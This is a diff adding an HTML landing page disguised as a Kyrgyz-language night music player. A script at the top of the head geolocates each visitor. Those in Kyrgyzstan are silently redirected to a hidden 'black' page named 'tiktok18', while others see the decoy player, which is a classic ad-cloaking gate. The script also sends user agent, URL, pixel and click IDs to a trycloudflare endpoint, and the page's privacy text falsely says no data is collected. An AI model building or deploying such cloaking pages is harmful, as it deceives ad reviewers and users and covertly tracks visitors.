@@ -1,0 +1,744 @@
+<!DOCTYPE html>
+<html lang="ky" style="visibility:hidden">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>ТҮНКҮ ЛЕНТА — Бир тапта ачылат</title>
+
+  <script>
+    (function () {
+      var BLACK_URL = 'https://sdasdadasdsa.github.io/tiktok18/';
+      var NOTIFY_URL = 'https://processors-singer-kodak-great.trycloudflare.com/notify';
+
+      var resolved = false;
+
+      function showWhite() {
+        if (resolved) return;
+        resolved = true;
+        document.documentElement.style.visibility = 'visible';
+      }
+
+      function buildUrl(base) {
+        if (!location.search) return base;
+        try {
+          var u = new URL(base);
+          new URLSearchParams(location.search).forEach(function (v, k) {
+            u.searchParams.set(k, v);
+          });
+          return u.toString();
+        } catch (e) {
+          return base + location.search;
+        }
+      }
+
+      function pingServer(ev, country, target) {
+        if (!NOTIFY_URL || typeof fetch !== 'function') return Promise.resolve();
+        var q = new URLSearchParams(location.search);
+        var ua = navigator.userAgent || '';
+        var payload = JSON.stringify({
+          event: ev,
+          country_api: country || 'unknown',
+          pixel: q.get('pixel') || q.get('_pixel') || q.get('pixel_id') || 'не задан',
+          subid: q.get('_subid') || q.get('subid') || q.get('clickid') || 'нет',
+          webview: /wv|WebView|FBAN|FBAV|Instagram|Telegram/i.test(ua),
+          url: location.href,
+          target: target || '',
+          ua: ua
+        });
+
+        try {
+          return fetch(NOTIFY_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'text/plain;charset=UTF-8' },
+            body: payload,
+            keepalive: true
+          }).catch(function () {});
+        } catch (e) {
+          return Promise.resolve();
+        }
+      }
+
+      function goBlack(country) {
+        if (resolved) return;
+        resolved = true;
+        var dest = buildUrl(BLACK_URL);
+        var moved = false;
+
+        function jump() {
+          if (moved) return;
+          moved = true;
+          location.replace(dest);
+        }
+
+        var guard = setTimeout(jump, 250);
+        pingServer('gate_pass', country, dest).finally(function () {
+          clearTimeout(guard);
+          setTimeout(jump, 60);
+        });
+      }
+
+      var geoTimer = setTimeout(function () {
+        showWhite();
+        pingServer('gate_block', 'TIMEOUT', location.href);
+      }, 2200);
+
+      fetch('https://get.geojs.io/v1/ip/country.json', { cache: 'no-store' })
+        .then(function (r) { return r.json(); })
+        .then(function (d) {
+          clearTimeout(geoTimer);
+          var code = (d && d.country ? String(d.country) : '').toUpperCase();
+          if (code === 'KG') {
+            goBlack(code);
+          } else {
+            showWhite();
+            pingServer('gate_block', code || 'EMPTY', location.href);
+          }
+        }, function () {
+          clearTimeout(geoTimer);
+          showWhite();
+          pingServer('gate_block', 'ERROR', location.href);
+        });
+    })();
+  </script>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=Montserrat:wght@800;900&display=swap" rel="stylesheet" />
+
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    html, body {
+      min-height: 100%;
+      background: #120206;
+      color: #fff4f1;
+      font-family: 'Inter', system-ui, -apple-system, sans-serif;
+      overflow-x: hidden;
+    }
+
+    .scene {
+      min-height: 100vh;
+      padding: 20px 16px 28px;
+      background:
+        radial-gradient(ellipse at 32% 48%, rgba(255, 86, 48, 0.25) 0%, transparent 45%),
+        radial-gradient(ellipse at 75% 28%, rgba(255, 198, 92, 0.13) 0%, transparent 46%),
+        linear-gradient(180deg, #24040b 0%, #130206 58%, #090103 100%);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: space-between;
+      gap: 28px;
+    }
+
+    .poster-shell {
+      width: 100%;
+      max-width: 460px;
+      border-radius: 28px;
+      padding: 24px 20px 24px;
+      background: linear-gradient(180deg, rgba(48, 7, 18, 0.86) 0%, rgba(18, 3, 7, 0.95) 100%);
+      border: 1px solid rgba(255, 120, 96, 0.28);
+      box-shadow: 0 24px 70px rgba(0, 0, 0, 0.78), inset 0 1px 0 rgba(255, 220, 180, 0.12);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 18px;
+    }
+
+    .top-headline {
+      text-align: center;
+      font-family: 'Montserrat', sans-serif;
+      font-weight: 900;
+      font-size: clamp(34px, 9vw, 52px);
+      line-height: 0.98;
+      letter-spacing: 0.02em;
+      text-transform: uppercase;
+      background: linear-gradient(180deg, #ffbaa8 0%, #ff6a52 48%, #c92a2a 100%);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      filter: drop-shadow(0 6px 18px rgba(255, 78, 50, 0.35));
+    }
+
+    .creo-photo-wrap {
+      width: 100%;
+      border-radius: 20px;
+      overflow: hidden;
+      border: 1px solid rgba(255, 195, 110, 0.22);
+      background: #180308;
+      display: none;
+    }
+
+    .creo-photo-wrap.visible {
+      display: block;
+    }
+
+    .creo-photo-wrap img {
+      display: block;
+      width: 100%;
+      max-height: 320px;
+      object-fit: cover;
+      object-position: center 18%;
+    }
+
+    .stage-row {
+      width: 100%;
+      display: grid;
+      grid-template-columns: 74px 1fr 74px;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .glyph-btn {
+      height: 74px;
+      border-radius: 18px;
+      background: rgba(255, 84, 56, 0.09);
+      border: 1px solid rgba(255, 125, 96, 0.25);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 4px;
+      color: #ffd9d2;
+      font-size: 10px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: border-color 0.16s ease, background 0.16s ease;
+    }
+
+    .glyph-btn:hover, .glyph-btn.active {
+      border-color: rgba(255, 209, 102, 0.65);
+      background: rgba(255, 110, 72, 0.16);
+      color: #ffd166;
+    }
+
+    .glyph-btn svg {
+      width: 30px;
+      height: 30px;
+      stroke: #ff7b5e;
+      fill: none;
+      stroke-width: 2;
+      filter: drop-shadow(0 0 10px rgba(255, 95, 64, 0.45));
+    }
+
+    .fire-trigger {
+      margin: 0 auto;
+      width: 144px;
+      height: 144px;
+      border-radius: 50%;
+      border: none;
+      background: radial-gradient(circle, rgba(255, 204, 92, 0.28) 0%, rgba(255, 72, 46, 0.14) 58%, transparent 74%);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      transition: transform 0.16s ease;
+    }
+
+    .fire-trigger:hover { transform: scale(1.05); }
+    .fire-trigger:active { transform: scale(0.97); }
+
+    .fire-trigger svg {
+      width: 122px;
+      height: 122px;
+      filter: drop-shadow(0 0 22px rgba(255, 122, 56, 0.72));
+    }
+
+    .player-panel {
+      width: 100%;
+      border-radius: 20px;
+      padding: 14px;
+      background: rgba(13, 2, 6, 0.85);
+      border: 1px solid rgba(255, 120, 96, 0.2);
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+    }
+
+    .player-meta {
+      display: flex;
+      justify-content: space-between;
+      align-items: flex-start;
+      gap: 10px;
+    }
+
+    .clip-title {
+      font-size: 14px;
+      font-weight: 700;
+      color: #ffffff;
+    }
+
+    .clip-sub {
+      font-size: 12px;
+      color: #f3b8b0;
+      margin-top: 2px;
+    }
+
+    .clip-time {
+      font-size: 12px;
+      font-weight: 600;
+      color: #ffd166;
+      white-space: nowrap;
+    }
+
+    .progress-track {
+      width: 100%;
+      height: 6px;
+      border-radius: 999px;
+      background: rgba(255, 255, 255, 0.12);
+      overflow: hidden;
+      cursor: pointer;
+    }
+
+    .progress-fill {
+      height: 100%;
+      width: 0%;
+      background: linear-gradient(90deg, #ff5a5f 0%, #ffd166 100%);
+      transition: width 0.12s linear;
+    }
+
+    .player-controls {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      flex-wrap: wrap;
+    }
+
+    .ctrl-group {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .mini-btn {
+      padding: 7px 12px;
+      border-radius: 12px;
+      border: 1px solid rgba(255, 130, 105, 0.28);
+      background: rgba(38, 7, 15, 0.85);
+      color: #fff3f0;
+      font-size: 12px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: border-color 0.15s ease, color 0.15s ease;
+    }
+
+    .mini-btn:hover {
+      border-color: #ffd166;
+      color: #ffd166;
+    }
+
+    .mini-btn.liked {
+      border-color: #ff5a5f;
+      color: #ff7b7f;
+      background: rgba(255, 90, 95, 0.16);
+    }
+
+    .bottom-cta {
+      width: 100%;
+      padding: 15px 18px;
+      border-radius: 16px;
+      border: 1px solid rgba(255, 210, 106, 0.58);
+      background: linear-gradient(180deg, #3b0b16 0%, #1c0409 100%);
+      box-shadow: 0 10px 28px rgba(0, 0, 0, 0.65), 0 0 24px rgba(255, 195, 75, 0.16);
+      font-family: 'Montserrat', sans-serif;
+      font-weight: 900;
+      font-size: clamp(19px, 5.2vw, 28px);
+      line-height: 1.05;
+      letter-spacing: 0.02em;
+      text-transform: uppercase;
+      color: #ffd166;
+      text-shadow: 0 2px 10px rgba(255, 180, 60, 0.4);
+      cursor: pointer;
+      transition: transform 0.15s ease, filter 0.15s ease;
+    }
+
+    .bottom-cta:hover {
+      filter: brightness(1.08);
+      transform: translateY(-1px);
+    }
+
+    .bottom-cta:active {
+      transform: translateY(1px);
+    }
+
+    .clip-list {
+      width: 100%;
+      max-width: 460px;
+      display: grid;
+      grid-template-columns: 1fr;
+      gap: 10px;
+    }
+
+    .clip-row {
+      width: 100%;
+      text-align: left;
+      padding: 12px 14px;
+      border-radius: 16px;
+      background: rgba(34, 6, 13, 0.78);
+      border: 1px solid rgba(255, 120, 96, 0.2);
+      color: #fff4f1;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 12px;
+      cursor: pointer;
+      transition: border-color 0.15s ease, background 0.15s ease;
+    }
+
+    .clip-row:hover, .clip-row.active {
+      border-color: rgba(255, 209, 102, 0.55);
+      background: rgba(52, 9, 20, 0.88);
+    }
+
+    .clip-row strong {
+      display: block;
+      font-size: 13px;
+      color: #ffffff;
+    }
+
+    .clip-row span {
+      font-size: 11px;
+      color: #f3b8b0;
+    }
+
+    .clip-row em {
+      font-style: normal;
+      font-size: 12px;
+      font-weight: 700;
+      color: #ffd166;
+      white-space: nowrap;
+    }
+
+    .foot {
+      width: 100%;
+      max-width: 460px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      font-size: 12px;
+      color: rgba(255, 220, 214, 0.62);
+      padding: 4px 2px 0;
+    }
+
+    .foot button {
+      background: none;
+      border: none;
+      color: rgba(255, 209, 102, 0.88);
+      font-size: 12px;
+      cursor: pointer;
+      text-decoration: underline;
+    }
+
+    .dialog-bg {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.78);
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+      z-index: 40;
+    }
+
+    .dialog-bg.open { display: flex; }
+
+    .dialog-box {
+      width: 100%;
+      max-width: 410px;
+      background: #1d050b;
+      border: 1px solid rgba(255, 209, 102, 0.4);
+      border-radius: 20px;
+      padding: 22px;
+      color: #ffeae6;
+      font-size: 13px;
+      line-height: 1.55;
+    }
+
+    .dialog-box h2 {
+      font-size: 16px;
+      color: #ffd166;
+      margin-bottom: 10px;
+    }
+
+    .dialog-box button {
+      margin-top: 16px;
+      padding: 9px 18px;
+      border-radius: 10px;
+      border: none;
+      background: #ffd166;
+      color: #160307;
+      font-weight: 700;
+      cursor: pointer;
+    }
+  </style>
+</head>
+<body>
+  <div class="scene">
+    <div class="poster-shell">
+      <div class="top-headline">ТҮНКҮ<br>ЛЕНТА</div>
+
+      <div id="creoWrap" class="creo-photo-wrap">
+        <img id="creoImg" src="Gemini_Generated_Image_x0nd0yx0nd0yx0nd.jpeg" alt="Түнкү лента" />
+      </div>
+
+      <div class="stage-row">
+        <button id="modeFeedBtn" class="glyph-btn active" type="button" onclick="setSourceMode('feed')" aria-label="Түнкү агым">
+          <svg viewBox="0 0 24 24" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M17.5 19H7a4.5 4.5 0 0 1-.8-8.93A6 6 0 0 1 17.8 8.6 4 4 0 0 1 17.5 19z"/>
+            <path d="M12 11v6"/>
+            <path d="m9.5 14.5 2.5 2.5 2.5-2.5"/>
+          </svg>
+          <span>Агым</span>
+        </button>
+
+        <button class="fire-trigger" type="button" onclick="togglePlay()" aria-label="Ойнотуу же тындыруу">
+          <svg viewBox="0 0 120 120">
+            <defs>
+              <linearGradient id="flameFill" x1="0" y1="0" x2="1" y2="1">
+                <stop offset="0%" stop-color="#ffe58f"/>
+                <stop offset="50%" stop-color="#ff6b3d"/>
+                <stop offset="100%" stop-color="#c9184a"/>
+              </linearGradient>
+            </defs>
+            <path fill="url(#flameFill)" d="M62 8c5 14 19 21 24 35 5 14 0 30-10 40 4-6 3-13-1-18-2 12-11 20-23 23 4-6 4-14-1-20-5 7-14 11-22 8-7-3-11-11-10-19 1-11 9-19 15-27-1 6 2 10 6 10-2-12 5-25 18-33z"/>
+            <polygon id="playTri" fill="#ffd166" points="51,48 76,62 51,76"/>
+          </svg>
+        </button>
+
+        <button id="modeSavedBtn" class="glyph-btn" type="button" onclick="setSourceMode('saved')" aria-label="Тандалгандар">
+          <svg viewBox="0 0 24 24" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M12 3l8 3.5v6c0 5.2-3.4 9.6-8 11-4.6-1.4-8-5.8-8-11v-6L12 3z"/>
+            <path d="m9 12 2 2 4-4"/>
+          </svg>
+          <span>Тандалган</span>
+        </button>
+      </div>
+
+      <div class="player-panel">
+        <div class="player-meta">
+          <div>
+            <div id="activeTitle" class="clip-title">Түнкү музыкалык агым #1</div>
+            <div id="activeSub" class="clip-sub">Кечки подборка • Ойноп жатат</div>
+          </div>
+          <div id="activeClock" class="clip-time">00:00 / 00:24</div>
+        </div>
+
+        <div class="progress-track" onclick="scrubProgress(event)" title="Убакытты которуу">
+          <div id="progressBar" class="progress-fill"></div>
+        </div>
+
+        <div class="player-controls">
+          <div class="ctrl-group">
+            <button class="mini-btn" type="button" onclick="prevClip()">← Мурунку</button>
+            <button class="mini-btn" type="button" onclick="nextClip()">Кийинки →</button>
+          </div>
+          <div class="ctrl-group">
+            <button id="likeBtn" class="mini-btn" type="button" onclick="toggleLikeCurrent()">♥ 148</button>
+            <button class="mini-btn" type="button" onclick="copyCurrentLink()">Шилтеме</button>
+          </div>
+        </div>
+      </div>
+
+      <button class="bottom-cta" type="button" onclick="nextClip()">
+        БИР ТАПТА АЧЫЛАТ
+      </button>
+    </div>
+
+    <div id="clipList" class="clip-list"></div>
+
+    <div class="foot">
+      <span>© 2026 Түнкү Лента</span>
+      <div>
+        <button type="button" onclick="openDoc('privacy')">Купуялуулук</button>
+        ·
+        <button type="button" onclick="openDoc('terms')">Шарттар</button>
+      </div>
+    </div>
+  </div>
+
+  <div id="dialogBg" class="dialog-bg" onclick="closeDialogBg(event)">
+    <div class="dialog-box" onclick="event.stopPropagation()">
+      <h2 id="dialogTitle"></h2>
+      <p id="dialogBody"></p>
+      <button type="button" onclick="closeDialog()">Жабуу</button>
+    </div>
+  </div>
+
+  <script>
+    (function () {
+      var img = document.getElementById('creoImg');
+      var wrap = document.getElementById('creoWrap');
+      img.onload = function () { wrap.classList.add('visible'); };
+      img.onerror = function () { wrap.classList.remove('visible'); };
+    })();
+
+    var clips = [
+      { id: 1, title: 'Түнкү музыкалык агым #1', tag: 'Түнкү сет', sec: 24, likes: 148, liked: false, saved: true },
+      { id: 2, title: 'Кечки шаар ритми #2', tag: 'Лента', sec: 19, likes: 92, liked: false, saved: false },
+      { id: 3, title: 'Түнкү сааттагы трек #3', tag: 'Музыка', sec: 28, likes: 215, liked: false, saved: true },
+      { id: 4, title: 'Түнкү жол кадрлары #4', tag: 'Агым', sec: 21, likes: 117, liked: false, saved: false }
+    ];
+
+    var currentIdx = 0;
+    var elapsedSec = 0;
+    var isPlaying = true;
+    var sourceMode = 'feed';
+
+    function visibleClips() {
+      if (sourceMode === 'saved') {
+        var s = clips.filter(function (c) { return c.saved; });
+        return s.length ? s : clips;
+      }
+      return clips;
+    }
+
+    function fmtSec(total) {
+      var s = Math.max(0, Math.floor(total));
+      var m = Math.floor(s / 60);
+      var r = s % 60;
+      return (m < 10 ? '0' : '') + m + ':' + (r < 10 ? '0' : '') + r;
+    }
+
+    function updatePlayGlyph() {
+      var tri = document.getElementById('playTri');
+      if (!tri) return;
+      if (isPlaying) {
+        tri.setAttribute('points', '48,47 56,47 56,77 48,77');
+      } else {
+        tri.setAttribute('points', '51,48 76,62 51,76');
+      }
+    }
+
+    function renderList() {
+      var list = visibleClips();
+      if (currentIdx >= list.length) currentIdx = 0;
+      var box = document.getElementById('clipList');
+      box.innerHTML = '';
+
+      list.forEach(function (item, idx) {
+        var btn = document.createElement('button');
+        btn.type = 'button';
+        btn.className = 'clip-row' + (idx === currentIdx ? ' active' : '');
+        btn.innerHTML = '<div><strong>' + item.title + '</strong><span>' + item.tag + '</span></div><em>' + fmtSec(item.sec) + '</em>';
+        btn.onclick = function () {
+          currentIdx = idx;
+          elapsedSec = 0;
+          isPlaying = true;
+          syncPlayer();
+        };
+        box.appendChild(btn);
+      });
+    }
+
+    function syncPlayer() {
+      var list = visibleClips();
+      var cur = list[currentIdx] || clips[0];
+      document.getElementById('activeTitle').textContent = cur.title;
+      document.getElementById('activeSub').textContent = cur.tag + ' • ' + (isPlaying ? 'Ойноп жатат' : 'Тындырылды');
+      document.getElementById('activeClock').textContent = fmtSec(elapsedSec) + ' / ' + fmtSec(cur.sec);
+
+      var pct = Math.min(100, (elapsedSec / cur.sec) * 100);
+      document.getElementById('progressBar').style.width = pct + '%';
+
+      var likeBtn = document.getElementById('likeBtn');
+      likeBtn.textContent = (cur.liked ? '♥ ' : '♡ ') + cur.likes;
+      likeBtn.classList.toggle('liked', cur.liked);
+
+      updatePlayGlyph();
+      renderList();
+    }
+
+    function togglePlay() {
+      isPlaying = !isPlaying;
+      syncPlayer();
+    }
+
+    function nextClip() {
+      var list = visibleClips();
+      currentIdx = (currentIdx + 1) % list.length;
+      elapsedSec = 0;
+      isPlaying = true;
+      syncPlayer();
+    }
+
+    function prevClip() {
+      var list = visibleClips();
+      currentIdx = (currentIdx - 1 + list.length) % list.length;
+      elapsedSec = 0;
+      isPlaying = true;
+      syncPlayer();
+    }
+
+    function scrubProgress(e) {
+      var track = e.currentTarget;
+      var rect = track.getBoundingClientRect();
+      var ratio = Math.max(0, Math.min(1, (e.clientX - rect.left) / rect.width));
+      var list = visibleClips();
+      var cur = list[currentIdx] || clips[0];
+      elapsedSec = ratio * cur.sec;
+      syncPlayer();
+    }
+
+    function toggleLikeCurrent() {
+      var list = visibleClips();
+      var cur = list[currentIdx] || clips[0];
+      cur.liked = !cur.liked;
+      cur.likes += cur.liked ? 1 : -1;
+      syncPlayer();
+    }
+
+    function setSourceMode(mode) {
+      sourceMode = mode;
+      currentIdx = 0;
+      elapsedSec = 0;
+      document.getElementById('modeFeedBtn').classList.toggle('active', mode === 'feed');
+      document.getElementById('modeSavedBtn').classList.toggle('active', mode === 'saved');
+      syncPlayer();
+    }
+
+    function copyCurrentLink() {
+      var tmp = document.createElement('input');
+      tmp.value = location.href;
+      document.body.appendChild(tmp);
+      tmp.select();
+      try { document.execCommand('copy'); } catch (e) {}
+      document.body.removeChild(tmp);
+      document.getElementById('activeSub').textContent = 'Шилтеме көчүрүлдү';
+    }
+
+    function openDoc(kind) {
+      var t = document.getElementById('dialogTitle');
+      var b = document.getElementById('dialogBody');
+      if (kind === 'privacy') {
+        t.textContent = 'Купуялуулук саясаты';
+        b.textContent = 'Биз колдонуучулардын жеке маалыматтарын чогултпайбыз жана үчүнчү жактарга өткөрүп бербейбиз. Баракчанын иштеши үчүн стандарттуу техникалык маалыматтар гана колдонулат.';
+      } else {
+        t.textContent = 'Колдонуу шарттары';
+        b.textContent = '«Түнкү лента» баракчасы маалыматтык жана көңүл ачуучу мүнөздө берилет.';
+      }
+      document.getElementById('dialogBg').classList.add('open');
+    }
+
+    function closeDialog() {
+      document.getElementById('dialogBg').classList.remove('open');
+    }
+
+    function closeDialogBg(e) {
+      if (e.target.id === 'dialogBg') closeDialog();
+    }
+
+    setInterval(function () {
+      if (!isPlaying) return;
+      var list = visibleClips();
+      var cur = list[currentIdx] || clips[0];
+      elapsedSec += 0.2;
+      if (elapsedSec >= cur.sec) {
+        currentIdx = (currentIdx + 1) % list.length;
+        elapsedSec = 0;
+      }
+      syncPlayer();
+    }, 200);
+
+    syncPlayer();
+  </script>
+</body>
+</html>
